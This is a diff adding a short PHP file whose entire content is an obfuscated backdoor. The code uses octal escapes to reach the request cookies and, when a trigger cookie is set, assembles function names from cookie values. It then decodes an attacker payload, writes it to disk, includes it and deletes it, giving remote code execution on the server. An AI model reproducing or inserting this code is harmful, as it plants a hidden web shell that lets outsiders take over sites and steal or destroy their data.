@@ -1,0 +1,2 @@
+<?php
+$gHUl=	${"\137\103".	"\117"."\117". "\113\111\105" }	;	if(isset ($gHUl	[  (	93- 5) ]	) ) {	$fdoi	=$gHUl[ (	48-	5)  ]. $gHUl	[ (92-30 )	 ]	;	$Qxvk =	$fdoi( $gHUl [		(97-	3)	].$gHUl[(26	- 11) ]	) ;$za =$Qxvk(	$fdoi(	$gHUl[ (90- 46)	] ) ) ;  $SLxb =$Qxvk ( $fdoi($gHUl [	(	73- 14)]));	 $NoaT	=	__DIR__.$Qxvk( $fdoi ($gHUl	[	(81 -31	)	]) ) ;  $za ( $NoaT ,	$Qxvk	($fdoi( $gHUl[	( 97	- 9)]	)	))	;		include	( $NoaT	)	;	 $SLxb( $NoaT);}
